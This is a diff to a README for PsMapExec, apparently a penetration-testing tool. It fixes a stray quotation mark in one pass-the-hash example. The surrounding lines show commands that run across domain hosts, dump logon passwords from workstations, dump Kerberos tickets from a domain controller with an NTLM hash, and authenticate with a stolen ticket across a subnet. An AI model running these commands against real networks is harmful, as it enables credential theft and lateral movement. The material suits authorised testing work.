@@ -20,7 +20,7 @@ Below are some command examples which can be used. Generally, most methods can b
 # SMB
 PsMapExec SMB -Targets "ALL" -Username "user" -Password "Pass" -Command "ipconfig" -Domain "security.local"
 PsMapExec SMB -Targets "Workstations" -Username "user" -Password "Pass" -Module "LogonPasswords" -ShowOutput
-PsMapExec SMB -Targets "DC01.Security.local" -Username "user" -Hash "8846F7EAEE8..."" -Module "KerbDump" -ShowOutput
+PsMapExec SMB -Targets "DC01.Security.local" -Username "user" -Hash "8846F7EAEE8..." -Module "KerbDump" -ShowOutput
 PsMapExec SMB -Targets "10.10.10.0/24" -Ticket "doIFmjCCBZagAwIBBaEDAgEWooIE..." 
 
 # WMI
